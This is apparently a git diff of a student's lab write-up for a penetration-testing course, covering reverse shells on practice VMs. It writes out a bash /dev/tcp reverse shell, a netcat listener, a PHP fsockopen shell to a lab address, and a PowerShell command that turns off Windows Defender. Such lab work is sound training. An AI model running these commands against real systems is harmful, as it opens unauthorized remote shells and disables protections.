@@ -24,6 +24,10 @@ This assignment was brief and pretty easy. I had to look back at the older lab d
 
 A reverse shell occurs when we convince the target to connect to the attacker.  This vastly simplifies command and control because firewall egress rules are nearly always more permissive than ingress rules. Even so, Windows 10 will present us with a problem. In the spirit of living off the land, we will spend some time using target native tools (as opposed to uploading or installing nc on the target) to create a command and control channel between the target and kali.  The "target" is not actually a pen testing target but just a generic Rocky 8.5 Linux server that we can practice on. Some exercises will leverage our previously exploited systems.
 
+### Reverse Shells Documentation
+
+Reverse shells allow compromised targets to initiate outbound connections back to an attacker's listener, bypassing restrictive inbound firewall rules. In this lab, I used netcat listeners (nc -lvnp PORT) on Kali to catch connections from Linux targets using bash (bash -i >& /dev/tcp/IP/PORT 0>&1), Python, and PHP payloads executed through webshells and SSH access.
+
 ---
 
 1. Login to sec335-rocky(10.0.17.200) from kali using ssh and your cyber.local credentials.
@@ -42,3 +46,7 @@ A: For this one, I started the Netcat listener then on the other console ran *cu
 Q: Access your windows VM. Provide a screenshot similar to the one below that shows the unsuccessful execution of powershell via cmd.exe followed by the successful reverse shell after you figure out how to turn off Windows Defender.
 
 A: Make sure your Netcat listener is still running. On Windows, I used an Administrator Powershell and ran *Set-MpPreference -DisableRealtimeMonitoring $true* to disable Windows Defender, then the command worked. 
+
+Q: Hit the internet, see if you can create a python2,3 or php reverse shell on any of the linux targets. Provide a screenshot similar to the one below as well as the full text of the command used and the results of the id command invoked on the rocky through the reverse shell.
+
+A: I used https://www.revshells.com/ and got *php -r '$sock=fsockopen("10.0.17.101",4449);exec("sh <&3 >&3 2>&3");'*. I used PHP since Python3 wasn't enabled on Pippin. I also found a URL encoder so I could easily paste it in. This
